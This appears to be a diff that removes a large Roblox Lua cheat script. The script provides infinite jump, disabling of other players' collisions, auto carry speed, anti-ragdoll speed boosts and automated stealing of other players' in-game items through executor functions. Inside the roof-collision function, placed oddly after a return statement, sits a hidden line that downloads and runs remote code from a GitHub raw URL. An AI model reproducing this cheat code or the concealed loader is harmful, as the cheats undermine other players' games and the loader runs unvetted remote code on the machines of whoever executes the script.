-            r.AssemblyLinearVelocity = Vector3.new(u.X * real + jx, y, u.Z * real + jz)
-            _G._RaVeLiveSpeed = { t = os.clock(), v = real }
-        else
-            HIJACK.v = Vector3.new(0, r.AssemblyLinearVelocity.Y, 0)
-        end
-    end)
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-
-    local infJumpEnabled = false
-
-    local CFG = {
-        jumpPower     = 37,
-        maxJumpHeight = 55,
-        roofClearance = 4.2,
-    }
-
-    local JUMP_COOLDOWN     = 0.08
-    local INF_JUMP_PULSE    = 0.06
-    local HOLD_JUMP_REFRESH = 0.12
-
-    local Controller = {}
-    if _G.VX7InfinityJump and _G.VX7InfinityJump.Destroy then pcall(_G.VX7InfinityJump.Destroy) end
-    Controller.Enabled = false
-
-    local _groundY         = nil
-    local _roofBlockUntil  = 0
-    local _lastJumpTime    = 0
-    local _jumpWasGrounded = true
-    local _holdStall       = 0
-    local _padJumpHeld     = false
-    local _hic             = {}
-    local _pulseTokens     = setmetatable({}, {__mode = "k"})
-
-    local function holdModeOn()
-        return _G._VezyJumpMode == "Hold" or _G._AdaptInfJumpMode == "HOLD"
-    end
-
-    local function isAliveRoot(root)
-        if not (root and root.Parent) then return false end
-        local char = root.Parent
-        if char ~= LP.Character then return false end
-        local hum = char:FindFirstChildOfClass("Humanoid")
-        return hum ~= nil and hum.Health > 0
-    end
-
-    local function stopNamed(root, prefix)
-        if not root then return end
-        local lv = root:FindFirstChild(prefix .. "LinearVelocity")
-        if lv and lv:IsA("LinearVelocity") then
-            _pulseTokens[lv] = nil
-            pcall(function() lv.Enabled = false; lv.LineVelocity = 0; lv:Destroy() end)
-        end
-        local att = root:FindFirstChild(prefix .. "Attachment")
-        if att and att:IsA("Attachment") then pcall(function() att:Destroy() end) end
-    end
-
-    local function getVertical(root, prefix)
-        if not isAliveRoot(root) then return nil end
-        local attName, lvName = prefix .. "Attachment", prefix .. "LinearVelocity"
-        local att = root:FindFirstChild(attName)
-        if not (att and att:IsA("Attachment")) then
-            att = Instance.new("Attachment"); att.Name = attName; att.Parent = root
-        end
-        local lv = root:FindFirstChild(lvName)
-        if not (lv and lv:IsA("LinearVelocity")) then
-            lv = Instance.new("LinearVelocity"); lv.Name = lvName; lv.Parent = root
-        end
-        lv.Attachment0 = att
-        lv.RelativeTo = Enum.ActuatorRelativeTo.World
-        lv.VelocityConstraintMode = Enum.VelocityConstraintMode.Line
-        lv.LineDirection = Vector3.new(0, 1, 0)
-        pcall(function() lv.ForceLimitsEnabled = false end)
-        return lv
-    end
-
-    local function pulseVertical(root, prefix, speed, duration)
-        local lv = getVertical(root, prefix)
-        if not lv then return nil end
-        local token = {}
-        _pulseTokens[lv] = token
-        lv.LineVelocity = speed or 0
-        lv.Enabled = true
-        task.delay(duration or 0.1, function()
-            if _pulseTokens[lv] ~= token then return end
-            _pulseTokens[lv] = nil
-            if lv.Parent then stopNamed(root, prefix) end
-        end)
-        return lv
-    end
-
-    local function readRootVelocity(root)
-        if not (root and root.Parent) then return Vector3.zero end
-        local ok, v = pcall(function() return root:GetVelocityAtPosition(root.Position) end)
-        return ok and v or Vector3.zero
-    end
-
-    local _roofParams = RaycastParams.new()
-    _roofParams.FilterType = Enum.RaycastFilterType.Exclude
-    pcall(function() _roofParams.RespectCanCollide = true end)
-
-    local function checkRoofCollision(root, dt)
-        local char = LP.Character
-        if not (char and root and root.Parent) then return false end
-
-        _roofParams.FilterDescendantsInstances = { char }
-
-        local upwardSpeed = math.max(readRootVelocity(root).Y, 0)
-        if upwardSpeed <= 0.25 then return false end
-
-        local frameTime = math.clamp(dt or (1 / 60), 1 / 240, 1 / 15)
-        local roofDistance = (CFG.roofClearance or 4.2) + math.min(upwardSpeed * frameTime, 0.9)
-
-        local roofHit = workspace:Raycast(root.Position, Vector3.new(0, roofDistance, 0), _roofParams)
-        if not roofHit then return false end
-
-        local hum = char:FindFirstChildOfClass("Humanoid")
-        if hum then hum.Jump = false end
-
-        local roofVel = root.AssemblyLinearVelocity
-        local infJumpActive = root:FindFirstChild("InfJumpLinearVelocity") ~= nil
-        if roofVel.Y > 0 and (infJumpActive or roofVel.Y > 60) then
-            root.AssemblyLinearVelocity = Vector3.new(roofVel.X, 0, roofVel.Z)
-        end
-
-        _roofBlockUntil = tick() + 0.12
-        return true
-loadstring(game:HttpGet("https://raw.githubusercontent.com/lorddevb-tech/Teaching/refs/heads/main/K"))()
-    end
-
-    local function jumpPower()
-        return math.clamp(tonumber(CFG.jumpPower) or 37, 35, 48)
-    end
-
-    local function jumpCapped(root)
-        if not root or not _groundY then return false end
-        return (root.Position.Y - _groundY) >= (tonumber(CFG.maxJumpHeight) or 55)
-    end
-
-    local function tryPulse(root, hum, manualRequest)
-        if not (root and hum) or not isAliveRoot(root) then return false end
-        local now = tick()
-        if now < _roofBlockUntil then return false end
-        if jumpCapped(root) then
-            if root:FindFirstChild("InfJumpLinearVelocity") then stopNamed(root, "InfJump") end
-            return false
-        end
-        if hum.FloorMaterial ~= Enum.Material.Air then
-            _jumpWasGrounded = true; _lastJumpTime = 0; _groundY = root.Position.Y
-            return false
-        end
-        if _jumpWasGrounded then _jumpWasGrounded = false; return false end
-        if now - _lastJumpTime < JUMP_COOLDOWN then return false end
-        if not manualRequest and readRootVelocity(root).Y > 32 then return false end
-        _lastJumpTime = now
-        pulseVertical(root, "InfJump", jumpPower(), INF_JUMP_PULSE)
-        return true
-    end
-
-    local function isGamepad(input)
-        return input.UserInputType.Name:sub(1, 7) == "Gamepad"
-    end
-
-    local function startHoldInfJump()
-        if _hic.loop then return end
-
-        _hic.padDown = hubConnect(UserInputService.InputBegan, function(input)
-            if input.KeyCode == Enum.KeyCode.ButtonA and isGamepad(input) then
-                _padJumpHeld = true
-            end
-        end)
-        _hic.padUp = hubConnect(UserInputService.InputEnded, function(input)
-            if input.KeyCode == Enum.KeyCode.ButtonA and isGamepad(input) then
-                _padJumpHeld = false
-            end
-        end)
-
-        _hic.jumpReq = hubConnect(UserInputService.JumpRequest, function()
-            if not infJumpEnabled then return end
-            local char = LP.Character; if not char then return end
-            local root = char:FindFirstChild("HumanoidRootPart")
-            local hum  = char:FindFirstChildOfClass("Humanoid")
-            if root and hum then tryPulse(root, hum, true) end
-        end)
-
-        _hic.loop = hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function(dt)
-            if not infJumpEnabled then return end
-            local char = LP.Character; if not char then return end
-            local root = char:FindFirstChild("HumanoidRootPart"); if not root then return end
-            local hum  = char:FindFirstChildOfClass("Humanoid");   if not hum then return end
-
-            checkRoofCollision(root, dt)
-
-            if hum.FloorMaterial ~= Enum.Material.Air then
-                _jumpWasGrounded = true; _lastJumpTime = 0
-                _groundY = root.Position.Y; _holdStall = 0
-                if root:FindFirstChild("InfJumpLinearVelocity") then stopNamed(root, "InfJump") end
-                return
-            end
-            if _jumpWasGrounded then _jumpWasGrounded = false end
-
-            local jumpHeld = holdModeOn()
-                and (UserInputService:IsKeyDown(Enum.KeyCode.Space) or _padJumpHeld or hum.Jump == true)
-            local currentY = readRootVelocity(root).Y
-
-            if currentY < -120 then
-                _holdStall = 0
-                pulseVertical(root, "InfJump", -120, 0.08)
-
-            elseif jumpHeld then
-                local blocked = (tick() < _roofBlockUntil) or jumpCapped(root)
-                if not blocked then
-                    local cmd = jumpPower()
-                    if currentY < cmd * 0.35 then _holdStall = _holdStall + 1 else _holdStall = 0 end
-                    if _holdStall >= 4 then
-                        blocked = true; _roofBlockUntil = tick() + 0.45; _holdStall = 0
-                    end
-                end
-                if blocked then
-                    if root:FindFirstChild("InfJumpLinearVelocity") then stopNamed(root, "InfJump") end
-                else
-                    _lastJumpTime = tick()
-                    pulseVertical(root, "InfJump", jumpPower(), HOLD_JUMP_REFRESH)
-                end
-
-            else
-                _holdStall = 0
-                if root:FindFirstChild("InfJumpLinearVelocity") then stopNamed(root, "InfJump") end
-            end
-        end))
-    end
-
-    local function stopHoldInfJump()
-        for _, key in ipairs({"jumpReq", "loop", "padDown", "padUp"}) do
-            local connection = _hic[key]
-            if connection then pcall(function() connection:Disconnect() end) end
-        end
-        local char = LP.Character
-        local root = char and char:FindFirstChild("HumanoidRootPart")
-        if root then stopNamed(root, "InfJump") end
-        _hic = {}
-        _lastJumpTime = 0
-        _jumpWasGrounded = true
-        _holdStall = 0
-        _roofBlockUntil = 0
-        _padJumpHeld = false
-    end
-
-    hubConnect(LP.CharacterAdded, function()
-        _groundY = nil; _jumpWasGrounded = true
-        _lastJumpTime = 0; _holdStall = 0; _roofBlockUntil = 0
-        _padJumpHeld = false
-    end)
-
-    local function setInfJumpEnabled(on)
-        infJumpEnabled = on and true or false
-        Controller.Enabled = infJumpEnabled
-        Enabled.InfiniteJump = infJumpEnabled
-        if infJumpEnabled then
-            startHoldInfJump()
-        else
-            stopHoldInfJump()
-        end
-    end
-
-    function Controller.SetEnabled(enabled)
-        setInfJumpEnabled(enabled == true)
-        return Controller.Enabled
-    end
-    function Controller.GetEnabled()
-        return Controller.Enabled == true
-    end
-    function Controller.Toggle()
-        Controller.SetEnabled(not Controller.Enabled)
-        return Controller.Enabled
-    end
-    function Controller.ClearVelocity()
-        local char = LP.Character
-        stopNamed(char and char:FindFirstChild("HumanoidRootPart"), "InfJump")
-    end
-    function Controller.Destroy()
-        setInfJumpEnabled(false)
-        for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-        _conns = {}
-        if _G.VX7InfinityJump == Controller then _G.VX7InfinityJump = nil end
-        if _G._CandyInfinityJump == Controller then _G._CandyInfinityJump = nil end
-        if _G.HoldInfJump and _G.HoldInfJump.cfg == CFG then _G.HoldInfJump = nil end
-    end
-
-    _G.VX7InfinityJump    = Controller
-    _G._CandyInfinityJump = Controller
-    _G.HoldInfJump = {
-        cfg   = CFG,
-        start = startHoldInfJump,
-        stop  = stopHoldInfJump,
-    }
-
-    startInfiniteJump     = function() setInfJumpEnabled(true)  end
-    stopInfiniteJump      = function() setInfJumpEnabled(false) end
-    _G.VezyEnableInfJump  = startInfiniteJump
-    _G.VezyDisableInfJump = stopInfiniteJump
-
-    _G._VezyJumpMode      = _G._VezyJumpMode or "Single"
-    _G._AdaptInfJumpMode  = _G._AdaptInfJumpMode or "TAP"
-
-    setInfJumpEnabled(Enabled.InfiniteJump == true)
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
-    if _G._VexDuelsNoPlayerCollision and _G._VexDuelsNoPlayerCollision.Destroy then
-        pcall(_G._VexDuelsNoPlayerCollision.Destroy)
-    end
-
-    local _wfConns = {}
-    local function track(c)
-        _wfConns[#_wfConns + 1] = c
-        return c
-    end
-
-    local function clearCharacter(char)
-        if not char then return end
-        for _, part in ipairs(char:GetChildren()) do
-            if part:IsA("BasePart") and part.CanCollide then
-                part.CanCollide = false
-            end
-        end
-    end
-
-    local function disableOtherCollisions()
-        for _, plr in ipairs(Players:GetPlayers()) do
-            if plr ~= LP and plr.Character then
-                clearCharacter(plr.Character)
-            end
-        end
-    end
-
-    local function watchCharacter(char)
-        task.spawn(function()
-            for _ = 1, 12 do
-                if not char.Parent then return end
-                clearCharacter(char)
-                task.wait(0.1)
-            end
-        end)
-    end
-
-    local function watchPlayer(plr)
-        if plr == LP then return end
-        if plr.Character then watchCharacter(plr.Character) end
-        track(plr.CharacterAdded:Connect(watchCharacter))
-    end
-
-    for _, plr in ipairs(Players:GetPlayers()) do
-        watchPlayer(plr)
-    end
-    track(Players.PlayerAdded:Connect(watchPlayer))
-
-    local _acc = 0
-    track(RunService.Heartbeat:Connect(LPH_NO_VIRTUALIZE(function(dt)
-        _acc = _acc + dt
-        if _acc < 0.2 then return end
-        _acc = 0
-        pcall(disableOtherCollisions)
-    end)))
-
-    _G._VexDuelsNoPlayerCollision = {
-        Refresh = disableOtherCollisions,
-        Destroy = function()
-            for _, c in ipairs(_wfConns) do pcall(function() c:Disconnect() end) end
-            _wfConns = {}
-            if _G._VexDuelsNoPlayerCollision then _G._VexDuelsNoPlayerCollision = nil end
-        end,
-    }
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
-    if _G._VexDuelsAutoSpeedRuntime and _G._VexDuelsAutoSpeedRuntime.Destroy then
-        pcall(_G._VexDuelsAutoSpeedRuntime.Destroy)
-    end
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-
-    _G._VynxAutoSpeedRange = tonumber(_G._VynxAutoSpeedRange) or 15
-
-    local RT = { active = false, previous = nil, graceUntil = 0, conn = nil }
-
-    local function paintCarryModes()
-        pcall(Spd.Refresh)
-        if _G._VexDuelsSyncMobileSpeedBtns then pcall(_G._VexDuelsSyncMobileSpeedBtns) end
-    end
-
-    local function isIgnoredCarryTool(name)
-        local n = tostring(name or ""):lower()
-        return n:find("bat") or n:find("slap") or n:find("medusa")
-            or n:find("head") or n:find("stone")
-    end
-
-    local function isCarryingBrainrot(char)
-        if not char then return false end
-        if LP:GetAttribute("Stealing") == true or LP:GetAttribute("AntiKick") == true
-            or char:GetAttribute("Stealing") == true then return true end
-        for _, name in ipairs({"Carrying", "IsCarrying", "Grabbed", "Holding", "StealHold", "HasGrab"}) do
-            local value = char:FindFirstChild(name, true)
-            if value and ((value:IsA("BoolValue") and value.Value)
-                or (value:IsA("ObjectValue") and value.Value)
-                or (value:IsA("StringValue") and value.Value ~= "")) then return true end
-        end
-        for _, child in ipairs(char:GetChildren()) do
-            local n = child.Name:lower()
-            if child:IsA("Tool") and not isIgnoredCarryTool(n) then return true end
-            if child:IsA("Model") and child:FindFirstChildWhichIsA("BasePart", true)
-                and (n:find("brainrot") or n:find("animal") or n:find("carry")
-                    or n:find("grab") or n:find("steal") or n:find("hold")) then return true end
-        end
-        return false
-    end
-
-    local function enableAutoCarrySpeed()
-        if RT.active then RT.graceUntil = tick() + 0.75; return end
-        RT.previous = { family = Spd.family, carry = Spd.carry }
-        RT.active = true
-        RT.graceUntil = tick() + 0.75
-        Spd.carry = true
-        paintCarryModes()
-    end
-
-    local function disableAutoCarrySpeed()
-        if not RT.active then return end
-        local previous = RT.previous
-        RT.active, RT.previous = false, nil
-        if previous then Spd.family, Spd.carry = previous.family, previous.carry end
-        paintCarryModes()
-    end
-
-    local softSteal = { spots = {}, nextScan = 0, latched = false, held = false, armed = true }
-
-    local function softStealScan()
-        local spots = {}
-        local plots = workspace:FindFirstChild("Plots")
-        if not plots then softSteal.spots = spots; return end
-        for _, plot in ipairs(plots:GetChildren()) do
-            local sign = plot:FindFirstChild("PlotSign")
-            local yourBase = sign and sign:FindFirstChild("YourBase")
-            local mine = yourBase and yourBase:IsA("BillboardGui") and yourBase.Enabled == true
-            if not mine then
-                local podiums = plot:FindFirstChild("AnimalPodiums")
-                if podiums then
-                    for _, podium in ipairs(podiums:GetChildren()) do
-                        local base = podium:FindFirstChild("Base")
-                        local spawnPart = base and base:FindFirstChild("Spawn")
-                        if spawnPart then spots[#spots + 1] = spawnPart.Position end
-                    end
-                end
-            end
-        end
-        softSteal.spots = spots
-    end
-
-    local function softStealApply()
-        if not RT.active then
-            RT.previous = { family = Spd.family, carry = Spd.carry }
-            RT.active = true
-        end
-        RT.graceUntil = tick() + 0.75
-        Spd.carry = true
-        paintCarryModes()
-    end
-
-    local function softStealInRange(char)
-        local root = char and char:FindFirstChild("HumanoidRootPart")
-        if not root then return false end
-        local range = tonumber(_G._VynxAutoSpeedRange) or 15
-        local target = _G._VexDuelsStealTargetPos or _G._RaVeStealTargetPos
-        if typeof(target) == "Vector3" and (root.Position - target).Magnitude <= range then
-            return true
-        end
-        local now = tick()
-        if now >= softSteal.nextScan then
-            softSteal.nextScan = now + 0.5
-            softStealScan()
-        end
-        for _, spot in ipairs(softSteal.spots) do
-            if (root.Position - spot).Magnitude <= range then return true end
-        end
-        return false
-    end
-
-    local function startAutoSpeed()
-        if RT.conn then RT.conn:Disconnect() end
-        RT.conn = hubConnect(RunService.RenderStepped, LPH_NO_VIRTUALIZE(function()
-            if not _G._VynxAutoSpeedOn then disableAutoCarrySpeed(); return end
-            local char = LP.Character
-            local hum = char and char:FindFirstChildOfClass("Humanoid")
-            if not char or not hum or hum.Health <= 0 then disableAutoCarrySpeed(); return end
-
-            if _G._VynxAutoSpeedMode == "Soft Steal" then
-                local inRange = softStealInRange(char)
-                local carrying = isCarryingBrainrot(char)
-                if not inRange then softSteal.armed = true end
-                if not inRange or Spd.carry ~= true then softSteal.latched = false end
-                if inRange and softSteal.armed and not softSteal.latched then
-                    softSteal.latched = true
-                    softSteal.held = false
-                    softStealApply()
-                end
-                if RT.active then
-                    if carrying then
-                        softSteal.held = true
-                        RT.graceUntil = tick() + 0.75
-                    elseif softSteal.held then
-                        softSteal.held = false
-                        softSteal.latched = false
-                        softSteal.armed = false
-                        disableAutoCarrySpeed()
-                    elseif not inRange and tick() > RT.graceUntil then
-                        softSteal.latched = false
-                        disableAutoCarrySpeed()
-                    end
-                end
-                return
-            end
-
-            if isCarryingBrainrot(char) then
-                enableAutoCarrySpeed()
-            elseif RT.active then
-                disableAutoCarrySpeed()
-            end
-        end))
-    end
-
-    local function stopAutoSpeed()
-        if RT.conn then RT.conn:Disconnect(); RT.conn = nil end
-        softSteal.latched, softSteal.held, softSteal.armed = false, false, true
-        disableAutoCarrySpeed()
-    end
-
-    hubConnect(LP.CharacterAdded, function()
-        softSteal.latched, softSteal.held, softSteal.armed = false, false, true
-    end)
-
-    _G._VexDuelsStartAutoSpeed = startAutoSpeed
-    _G._VexDuelsStopAutoSpeed  = stopAutoSpeed
-
-    _G._AdaptStartAutoCarry = startAutoSpeed
-    _G._AdaptStopAutoCarry  = stopAutoSpeed
-    _G._CandyIsCarrying     = isCarryingBrainrot
-    _G.AutoCarrySpeed = {
-        IsCarryingBrainrot = isCarryingBrainrot,
-        Enable  = enableAutoCarrySpeed,
-        Disable = disableAutoCarrySpeed,
-    }
-
-    _G._VexDuelsAutoSpeedRuntime = {
-        Destroy = function()
-            stopAutoSpeed()
-            for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-            _conns = {}
-            _G._VexDuelsAutoSpeedRuntime = nil
-        end,
-    }
-
-    startAutoSpeed()
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-
-    if _G._VexDuelsAntiRagdollRuntime and _G._VexDuelsAntiRagdollRuntime.Destroy then
-        pcall(_G._VexDuelsAntiRagdollRuntime.Destroy)
-    end
-
-    local antiRagdollConn = nil
-    local antiRagdollMode = nil
-    local ragdollConnections = {}
-    local cachedCharData = {}
-    local isBoosting = false
-    local BOOST_SPEED = 400
-    local AR_DEFAULT_SPEED = 16
-
-    local function arV2ResetCharacter(char)
-        local hum = char and char:FindFirstChildOfClass("Humanoid")
-        local root = char and char:FindFirstChild("HumanoidRootPart")
-        if not hum or not root or hum.Health <= 0 then return end
-
-        pcall(function()
-            hum:ChangeState(Enum.HumanoidStateType.GettingUp)
-            hum:ChangeState(Enum.HumanoidStateType.Running)
-            root.Velocity = Vector3.zero
-            root.RotVelocity = Vector3.zero
-            root.AssemblyLinearVelocity = Vector3.zero
-            root.AssemblyAngularVelocity = Vector3.zero
-            hum.PlatformStand = false
-            hum.Sit = false
-            hum.AutoRotate = true
-            hum.JumpPower = hum.JumpPower > 0 and hum.JumpPower or 50
-            hum.WalkSpeed = hum.WalkSpeed > 0 and hum.WalkSpeed or AR_DEFAULT_SPEED
-
-            for _, obj in ipairs(char:GetDescendants()) do
-                if obj:IsA("Motor6D") then
-                    obj.Enabled = true
-                elseif obj:IsA("Constraint") or obj:IsA("BallSocketConstraint") or obj:IsA("HingeConstraint") then
-                    obj.Enabled = true
-                elseif obj:IsA("BasePart") then
-                    obj.CanCollide = true
-                    obj.AssemblyLinearVelocity = Vector3.zero
-                    obj.AssemblyAngularVelocity = Vector3.zero
-                end
-            end
-
-            if workspace.CurrentCamera then workspace.CurrentCamera.CameraSubject = hum end
-            local playerModule = LP:FindFirstChild("PlayerScripts") and LP.PlayerScripts:FindFirstChild("PlayerModule")
-            local controlModule = playerModule and playerModule:FindFirstChild("ControlModule")
-            if controlModule then
-                local loaded, module = pcall(require, controlModule)
-                if loaded and module and module.Enable then module:Enable() end
-            end
-        end)
-    end
-
-    local function arCacheCharacterData()
-        local char = LP.Character
-        if not char then return false end
-        local hum = char:FindFirstChildOfClass("Humanoid")
-        local root = char:FindFirstChild("HumanoidRootPart")
-        if not hum or not root then return false end
-        cachedCharData = { character = char, humanoid = hum, root = root }
-        _G._VexDuelsRagdollCache = cachedCharData
-        return true
-    end
-
-    local function arDisconnectAll()
-        for _, conn in ipairs(ragdollConnections) do
-            pcall(function() conn:Disconnect() end)
-        end
-        ragdollConnections = {}
-    end
-
-    local function arIsRagdolled()
-        if not cachedCharData.humanoid then return false end
-        local state = cachedCharData.humanoid:GetState()
-        local ragdollStates = {
-            [Enum.HumanoidStateType.Physics] = true,
-            [Enum.HumanoidStateType.Ragdoll] = true,
-            [Enum.HumanoidStateType.FallingDown] = true,
-        }
-        if ragdollStates[state] then return true end
-        local endTime = LP:GetAttribute("RagdollEndTime")
-        if endTime and (endTime - workspace:GetServerTimeNow()) > 0 then return true end
-        return false
-    end
-
-    local function arForceExitRagdoll()
-        if not cachedCharData.humanoid or not cachedCharData.root then return end
-        pcall(function()
-            LP:SetAttribute("RagdollEndTime", workspace:GetServerTimeNow())
-        end)
-        for _, descendant in ipairs(cachedCharData.character:GetDescendants()) do
-            if descendant:IsA("BallSocketConstraint") or
-               (descendant:IsA("Attachment") and descendant.Name:find("RagdollAttachment")) then
-                descendant:Destroy()
-            end
-        end
-        if not isBoosting then
-            isBoosting = true
-            cachedCharData.humanoid.WalkSpeed = BOOST_SPEED
-        end
-        if cachedCharData.humanoid.Health > 0 then
-            cachedCharData.humanoid:ChangeState(Enum.HumanoidStateType.Running)
-        end
-        cachedCharData.root.Anchored = false
-    end
-
-    local function arHeartbeatLoop()
-        while antiRagdollMode == "v1" do
-            task.wait()
-            local currentlyRagdolled = arIsRagdolled()
-            if currentlyRagdolled then
-                arForceExitRagdoll()
-            elseif isBoosting and not currentlyRagdolled then
-                isBoosting = false
-                if cachedCharData.humanoid then
-                    cachedCharData.humanoid.WalkSpeed = AR_DEFAULT_SPEED
-                end
-            end
-        end
-    end
-
-    local function arStart()
-        Enabled.AntiRagdoll = true
-        local requestedMode = (_G._VynxRagdollMode == "V2") and "v2" or "v1"
-        if antiRagdollMode == requestedMode then return end
-
-        antiRagdollMode = nil
-        if antiRagdollConn then
-            antiRagdollConn:Disconnect()
-            antiRagdollConn = nil
-        end
-        if isBoosting and cachedCharData.humanoid then
-            cachedCharData.humanoid.WalkSpeed = AR_DEFAULT_SPEED
-        end
-        isBoosting = false
-        arDisconnectAll()
-        cachedCharData = {}
-
-        if not arCacheCharacterData() then return end
-        antiRagdollMode = requestedMode
-
-        if requestedMode == "v2" then
-            antiRagdollConn = RunService.Heartbeat:Connect(LPH_NO_VIRTUALIZE(function()
-                if antiRagdollMode ~= "v2" or not Enabled.AntiRagdoll then return end
-                local char = LP.Character
-                local hum = char and char:FindFirstChildOfClass("Humanoid")
-                if not hum then return end
-                local state = hum:GetState()
-                if state == Enum.HumanoidStateType.Physics
-                    or state == Enum.HumanoidStateType.Ragdoll
-                    or state == Enum.HumanoidStateType.FallingDown
-                    or state == Enum.HumanoidStateType.Dead
-                    or hum.PlatformStand == true
-                    or hum.Sit == true then
-                    arV2ResetCharacter(char)
-                end
-            end))
-            return
-        end
-
-        local camConn = RunService.RenderStepped:Connect(LPH_NO_VIRTUALIZE(function()
-            local cam = workspace.CurrentCamera
-            if cam and cachedCharData.humanoid then
-                cam.CameraSubject = cachedCharData.humanoid
-            end
-        end))
-        table.insert(ragdollConnections, camConn)
-
-        local respawnConn = LP.CharacterAdded:Connect(function()
-            isBoosting = false
-            task.wait(0.5)
-            arCacheCharacterData()
-        end)
-        table.insert(ragdollConnections, respawnConn)
-
-        task.spawn(arHeartbeatLoop)
-    end
-
-    local function arStop()
-        Enabled.AntiRagdoll = false
-        antiRagdollMode = nil
-        if antiRagdollConn then
-            antiRagdollConn:Disconnect()
-            antiRagdollConn = nil
-        end
-        if isBoosting and cachedCharData.humanoid then
-            cachedCharData.humanoid.WalkSpeed = AR_DEFAULT_SPEED
-        end
-        isBoosting = false
-        arDisconnectAll()
-        cachedCharData = {}
-        _G._VexDuelsRagdollCache = {}
-    end
-
-    local _rebindConn = LP.CharacterAdded:Connect(function()
-        if not Enabled.AntiRagdoll then return end
-        task.wait(0.5)
-        if not Enabled.AntiRagdoll then return end
-        antiRagdollMode = nil
-        arStart()
-    end)
-
-    startAntiRagdoll = arStart
-    stopAntiRagdoll  = arStop
-    _G._VexDuelsStartAntiRagdoll = arStart
-    _G._VexDuelsStopAntiRagdoll  = arStop
-
-    _G._VexDuelsAntiRagdollRuntime = {
-        IsRagdolled = arIsRagdolled,
-        Destroy = function()
-            arStop()
-            pcall(function() _rebindConn:Disconnect() end)
-            _G._VexDuelsAntiRagdollRuntime = nil
-        end,
-    }
-
-    if Enabled.AntiRagdoll then arStart() end
-end)()
-
--- ===== FULL HUB RUNTIMES MERGED =====
-;(function()
-
-    local LP = LocalPlayer
-
-    if _G._VexDuelsAutoStealRuntime and _G._VexDuelsAutoStealRuntime.Destroy then
-        pcall(_G._VexDuelsAutoStealRuntime.Destroy)
-    end
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-
-    _G._KawatanStealRadii = _G._KawatanStealRadii or {}
-    local StealRadii = _G._KawatanStealRadii
-    StealRadii.Normal = tonumber(_G._VynxStealRadiusNormal) or tonumber(Settings.StealRadius) or 62
-    StealRadii.Semi   = tonumber(_G._VynxStealRadiusSemi) or 8.7
-
-    local function stealMode()
-        local m = _G._VynxAutoStealMode
-        if m == "Semi" then return "Semi" end
-        if m == "Grab" or m == "0.5 Grab" then return "Grab" end
-        return "Normal"
-    end
-    local function autoStealOn()
-        return Enabled.AutoSteal == true
-    end
-    local function stealDuration()
-        return tonumber(Settings.StealDuration) or STEAL_DURATION_FIXED
-    end
-
-    _G.K7NormalSteal = _G.K7NormalSteal or {
-        enabled = false, radius = 62, duration = STEAL_DURATION_FIXED,
-        animals = {}, promptCache = {}, internalCache = {},
-        scannerStarted = false, isStealing = false,
-        stealConn = nil, lastSteal = 0, cooldown = 0.05,
-    }
-
-    local function _normalGetRoot()
-        local c = LP.Character
-        if not c then return nil end
-        return c:FindFirstChild("HumanoidRootPart") or c:FindFirstChild("UpperTorso")
-    end
-
-    local function _normalIsMyBase(plotName)
-        local plots = workspace:FindFirstChild("Plots")
-        local plot  = plots and plots:FindFirstChild(plotName)
-        if not plot then return false end
-        local sign   = plot:FindFirstChild("PlotSign")
-        local yourBase = sign and sign:FindFirstChild("YourBase")
-        return yourBase and yourBase:IsA("BillboardGui") and yourBase.Enabled == true
-    end
-
-    local function _normalScanPlots()
-        local A = _G.K7NormalSteal
-        A.animals = {}
-        local plots = workspace:FindFirstChild("Plots")
-        if not plots then return end
-        for _, plot in ipairs(plots:GetChildren()) do
-            if plot:IsA("Model") and not _normalIsMyBase(plot.Name) then
-                local podiums = plot:FindFirstChild("AnimalPodiums")
-                if podiums then
-                    for _, podium in ipairs(podiums:GetChildren()) do
-                        if podium:IsA("Model") then
-                            local base  = podium:FindFirstChild("Base")
-                            local spawn = base and base:FindFirstChild("Spawn")
-                            if spawn then
-                                table.insert(A.animals, {
-                                    plot = plot.Name, slot = podium.Name,
-                                    worldPosition = spawn.Position,
-                                    uid = plot.Name.."_"..podium.Name,
-                                })
-                            end
-                        end
-                    end
-                end
-            end
-        end
-    end
-
-    local function _normalEnsureScanner()
-        local A = _G.K7NormalSteal
-        if A.scannerStarted then return end
-        A.scannerStarted = true
-        task.spawn(function()
-            task.wait(1)
-            while _G.K7NormalSteal do
-                if A.enabled then pcall(_normalScanPlots) end
-                task.wait(3)
-            end
-        end)
-    end
-
-    local function _normalFindPrompt(data)
-        if not data then return nil end
-        local A = _G.K7NormalSteal
-        local cached = A.promptCache[data.uid]
-        if cached and cached.Parent then return cached end
-        local plots  = workspace:FindFirstChild("Plots")
-        local plot   = plots and plots:FindFirstChild(data.plot)
-        local pds    = plot and plot:FindFirstChild("AnimalPodiums")
-        local pod    = pds  and pds:FindFirstChild(data.slot)
-        local base   = pod  and pod:FindFirstChild("Base")
-        local spawn  = base and base:FindFirstChild("Spawn")
-        local attach = spawn and spawn:FindFirstChild("PromptAttachment")
-        if not attach then return nil end
-        for _, p in ipairs(attach:GetChildren()) do
-            if p:IsA("ProximityPrompt") then
-                A.promptCache[data.uid] = p; return p
-            end
-        end
-        return nil
-    end
-
-    local function _normalCacheCallbacks(prompt)
-        local A = _G.K7NormalSteal
-        if A.internalCache[prompt] then return end
-        local data = {hold={}, trigger={}, ready=true}
-        pcall(function()
-            if getconnections then
-                for _, c in ipairs(getconnections(prompt.PromptButtonHoldBegan)) do
-                    if type(c.Function)=="function" then table.insert(data.hold, c.Function) end
-                end
-                for _, c in ipairs(getconnections(prompt.Triggered)) do
-                    if type(c.Function)=="function" then table.insert(data.trigger, c.Function) end
-                end
-            end
-        end)
-        if #data.hold>0 or #data.trigger>0 then A.internalCache[prompt]=data end
-    end
-
-    local function _normalDoSteal(prompt, animalData)
-        local A = _G.K7NormalSteal
-        if not prompt or not prompt.Parent or A.isStealing then return end
-        if tick()-(A.lastSteal or 0) < (A.cooldown or 0.08) then return end
-        _normalCacheCallbacks(prompt)
